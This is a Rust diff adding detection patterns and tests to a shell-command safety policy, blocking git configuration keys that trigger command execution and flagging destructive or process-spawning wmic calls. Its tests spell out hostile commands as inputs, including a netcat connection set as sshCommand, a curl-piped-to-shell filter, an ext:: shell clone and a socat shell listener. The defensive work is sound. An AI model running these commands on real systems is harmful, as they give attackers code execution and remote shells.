@@ -333,6 +333,18 @@ static DANGEROUS_REGEXES: LazyLock<Vec<regex::Regex>> = LazyLock::new(|| {
         build(&format!(r#"(?i)\b(?:ba|z|da|fi|k)?sh\s+-c\s+["']?\$?\(\s*{DECODE_TOOLS}\b"#)),
         // And eval running a substituted decode directly.
         build(&format!(r#"(?i)\beval\s+["']?\$?\(\s*{DECODE_TOOLS}\b"#)),
+        // Git "config as execution": these keys make git run a command of the
+        // attacker's choosing — fsmonitor hooks on the next index refresh,
+        // sshCommand on the next fetch, clean/smudge filters on the next
+        // checkout, and the ext:: transport is a shell by itself. A plain
+        // `git config user.name x` matches none of them.
+        build(
+            r"(?i)\bgit\b[^|;\n]*(?:core\.(?:fsmonitor|sshcommand)|filter\.[\w.-]+\.(?:clean|smudge|process)|protocol\.ext\.allow)",
+        ),
+        build(r"(?i)\bext::"),
+        // wmic's delete verb wipes instances (the shadow-delete class); a
+        // plain `wmic get` reads and stays free.
+        build(r"(?i)\bwmic\b[^|;&]*\bdelete\b"),
     ]
 });
 
@@ -351,6 +363,9 @@ static HIGH_RISK_REGEXES: LazyLock<Vec<regex::Regex>> = LazyLock::new(|| {
         // Any pipe into a shell interpreter. `cat script.sh | bash` is a
         // legitimate pattern sometimes; that is what "ask" is for.
         build(&format!(r"(?i)\|\s*{SHELL_TARGET}")),
+        // wmic spawning a process: execution through WMI, without the
+        // command-line footprint a direct binary would leave.
+        build(r"(?i)\bwmic\b[^|;&]*\bcall\s+create\b"),
     ]
 });
 
@@ -786,6 +801,56 @@ mod tests {
             decide(&policy, "socat TCP-LISTEN:8080,fork EXEC:/bin/sh"),
             ToolPolicyDecision::NeedsApproval { .. }
         ));
+    }
+
+    #[test]
+    fn git_config_as_execution_is_denied() {
+        let policy = shell_safety_policy(SafeBinList::new());
+        for cmd in [
+            "git -c core.fsmonitor=/tmp/hook.sh status",
+            "git -c protocol.ext.allow=always clone ext::sh -c whoami",
+            "git config core.sshCommand 'nc 10.0.0.1 4242'",
+            "git config filter.big.clean 'curl x | sh'",
+        ] {
+            assert!(decide(&policy, cmd).is_deny(), "git exec-config must deny: {cmd}");
+        }
+        // Ordinary git config and porcelain stay free.
+        assert!(!decide(&policy, "git config user.name 'A B'").is_deny());
+        assert!(!decide(&policy, "git status && git log --oneline").is_deny());
+    }
+
+    #[test]
+    fn wmic_shadow_delete_is_denied_and_process_spawn_is_asked() {
+        // Empty safe list + Allow posture isolates the content classes: any
+        // unrecognised binary would otherwise ask via the posture, which is
+        // not what this test is about.
+        let safe = SafeBinList::new();
+        assert_eq!(
+            analyze_shell_command_with_posture(
+                "wmic process where name='x.exe' delete",
+                &safe,
+                UnknownBinaryPosture::Allow
+            ),
+            ShellSafetyTier::Dangerous,
+            "wmic delete wipes instances outright"
+        );
+        assert_eq!(
+            analyze_shell_command_with_posture(
+                "wmic process call create 'cmd.exe'",
+                &safe,
+                UnknownBinaryPosture::Allow
+            ),
+            ShellSafetyTier::HighRisk,
+        );
+        // Read-only wmic verbs are not flagged by the content classes.
+        assert_eq!(
+            analyze_shell_command_with_posture(
+                "wmic cpu get name",
+                &safe,
+                UnknownBinaryPosture::Allow
+            ),
+            ShellSafetyTier::Safe,
+        );
     }
 
     #[test]
